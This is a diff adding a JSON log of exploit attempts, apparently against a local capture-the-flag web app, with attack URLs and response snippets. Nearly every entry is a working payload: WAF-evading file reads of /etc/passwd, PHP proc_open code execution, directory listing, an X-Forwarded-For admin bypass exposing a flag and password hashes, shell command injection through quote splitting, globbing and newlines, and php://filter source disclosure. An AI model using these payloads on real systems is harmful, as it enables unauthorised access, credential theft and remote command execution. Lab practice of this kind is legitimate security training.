@@ -1,0 +1,119 @@
+[
+  {
+    "name": "profile-lfi-split-string",
+    "class": "LFI",
+    "url": "http://127.0.0.1:9090/profile.php?msg=%5B%25+readfile%28%27%2Fet%27.%27c%2Fpass%27.%27wd%27%29%3B+%25%5D",
+    "status": 200,
+    "hit": true,
+    "snippet": "026-04-13\n\nMessage: root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nbin:x:2:2:bin:/bin:/usr/sbin/nologin\nsys",
+    "elapsed_ms": 26.28
+  },
+  {
+    "name": "profile-lfi-quantum-strreplace",
+    "class": "LFI (pure quantum)",
+    "url": "http://127.0.0.1:9090/profile.php?msg=%5B%25+readfile%28str_replace%28%27%E2%88%95%27%2C%27%2F%27%2C%27%E2%88%95etc%E2%88%95passwd%27%29%29%3B+%25%5D",
+    "status": 200,
+    "hit": true,
+    "snippet": "026-04-13\n\nMessage: root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nbin:x:2:2:bin:/bin:/usr/sbin/nologin\nsys",
+    "elapsed_ms": 2.87
+  },
+  {
+    "name": "profile-rce-proc-open",
+    "class": "RCE",
+    "url": "http://127.0.0.1:9090/profile.php?msg=%5B%25+%24h%3Dproc_open%28%22id%22%2C%5B1%3D%3E%5B%22pipe%22%2C%22w%22%5D%5D%2C%24p%29%3B+echo+stream_get_contents%28%24p%5B1%5D%29%3B+%25%5D",
+    "status": 200,
+    "hit": true,
+    "snippet": "026-04-13\n\nMessage: uid=33(www-data) gid=33(www-data) groups=33(www-data)\n</div>\n  <br>\n  <a href=\"/profile.php?name=Guest&msg=Hello+World\" ",
+    "elapsed_ms": 24.34
+  },
+  {
+    "name": "profile-rce-quantum-proc-open",
+    "class": "RCE (pure quantum)",
+    "url": "http://127.0.0.1:9090/profile.php?msg=%5B%25+%24c%3Dmb_substr%28%22%E2%9F%A8id%E2%9F%A9%22%2C1%2C2%29%3B+%24h%3Dproc_open%28%24c%2C%5B1%3D%3E%5B%22pipe%22%2C%22w%22%5D%5D%2C%24p%29%3B+echo+stream_get_contents%28%24p%5B1%5D%29%3B+%25%5D",
+    "status": 200,
+    "hit": true,
+    "snippet": "026-04-13\n\nMessage: uid=33(www-data) gid=33(www-data) groups=33(www-data)\n</div>\n  <br>\n  <a href=\"/profile.php?name=Guest&msg=Hello+World\" ",
+    "elapsed_ms": 13.67
+  },
+  {
+    "name": "profile-dirlist-scandir",
+    "class": "dir-list",
+    "url": "http://127.0.0.1:9090/profile.php?msg=%5B%25+echo+implode%28chr%2810%29%2Cscandir%28%27%2Fet%27.%27c%27%29%29%3B+%25%5D",
+    "status": 200,
+    "hit": true,
+    "snippet": "ease\npam.conf\npam.d\npasswd\npasswd-\nperl\nprofile\nprofile.d\nrc0.d\nrc1.d\nrc2.d\nrc3.d\nrc4.d\nrc5.d\nrc6.d\nrcS.d\nresolv.conf\nrmt\nsecurity\nselinux\ns",
+    "elapsed_ms": 5.39
+  },
+  {
+    "name": "admin-xff-auth-bypass-flag",
+    "class": "auth-bypass + flag",
+    "url": "http://127.0.0.1:9090/admin/index.php?_=1",
+    "status": 200,
+    "hit": true,
+    "snippet": "caf50;margin-top:0\">FLAG</h3>\n  <div class=\"flag\">CTF{CURRAHEE_101st_AIRBORNE_ARES_ZERO_DAY}\n</div>\n</div>\n\n<div class=\"panel\">\n  <h3 style=",
+    "elapsed_ms": 11.63
+  },
+  {
+    "name": "admin-xff-user-db-dump",
+    "class": "auth-bypass + creds",
+    "url": "http://127.0.0.1:9090/admin/index.php?_=1",
+    "status": 200,
+    "hit": true,
+    "snippet": "tyle=\"margin-top:0\">User Database</h3>\n  <table>\n    <tr><th>ID</th><th>Username</th><th>Password (MD5)</th><th>Role</th></tr>\n        <tr>\n",
+    "elapsed_ms": 8.33
+  },
+  {
+    "name": "admin-cmd-shell-concat-cat-passwd",
+    "class": "auth-bypass + RCE",
+    "url": "http://127.0.0.1:9090/admin/index.php?cmd=cat+%2Fet%27c%2F%27passwd",
+    "status": 200,
+    "hit": true,
+    "snippet": ";border-radius:4px\">root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nbin:x:2:2:bin:/bin:/usr/sbin/nologin\nsys",
+    "elapsed_ms": 5.88
+  },
+  {
+    "name": "admin-cmd-glob-cat-passwd",
+    "class": "auth-bypass + glob RCE",
+    "url": "http://127.0.0.1:9090/admin/index.php?cmd=cat+%2Fet%2A%2Fpasswd",
+    "status": 200,
+    "hit": true,
+    "snippet": ";border-radius:4px\">root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nbin:x:2:2:bin:/bin:/usr/sbin/nologin\nsys",
+    "elapsed_ms": 8.62
+  },
+  {
+    "name": "api-source-read-waf-php",
+    "class": "source disclosure",
+    "url": "http://127.0.0.1:9090/api/data.php?file=php%3A%2F%2Ffilter%2Fconvert.base64-encode%2Fresource%3D%2Fvar%2Fwww%2Fhtml%2Fwaf.php&action=read",
+    "status": 200,
+    "hit": true,
+    "snippet": "waf.php\",\"content\":\"PD9waHAKLyoqCiAqIEdBVU5UTEVUIFdBRiDigJQgYmxvY2tzIGNvbW1vbiBleHBsb2l0IHBhdHRlcm5zCiAqIEhhcmRlbmVkIGJ1dCBieXBhc3NhYmxlIHdp",
+    "elapsed_ms": 7.68
+  },
+  {
+    "name": "api-source-read-admin-index",
+    "class": "source disclosure",
+    "url": "http://127.0.0.1:9090/api/data.php?file=php%3A%2F%2Ffilter%2Fconvert.base64-encode%2Fresource%3D%2Fvar%2Fwww%2Fhtml%2Fadmin%2Findex.php&action=read",
+    "status": 200,
+    "hit": true,
+    "snippet": "dex.php\",\"content\":\"PD9waHAKLyoqCiAqIEFkbWluIHBhbmVsIOKAlCBhdXRoIGJ5cGFzcyB2dWxuZXJhYmlsaXRpZXMKICogQnlwYXNzIDE6IFgtRm9yd2FyZGVkLUZvcjogMTI3",
+    "elapsed_ms": 2.32
+  },
+  {
+    "name": "api-sqlite-dump",
+    "class": "database exfil",
+    "url": "http://127.0.0.1:9090/api/data.php?file=%2Fvar%2Fwww%2Fhtml%2Fdb.sqlite&action=read",
+    "status": 200,
+    "hit": false,
+    "snippet": "",
+    "elapsed_ms": 2.96
+  },
+  {
+    "name": "ping-newline-cmd-injection",
+    "class": "cmdi via newline",
+    "url": "http://127.0.0.1:9090/ping.php?host=8.8.8.8%0Aid",
+    "status": 200,
+    "hit": true,
+    "snippet": "911/18.880/2.969 ms\nuid=33(www-data) gid=33(www-data) groups=33(www-data)\n</pre>\n    <small style=\"color:#666\">Diagnostic tool for network c",
+    "elapsed_ms": 1029.47
+  }
+]
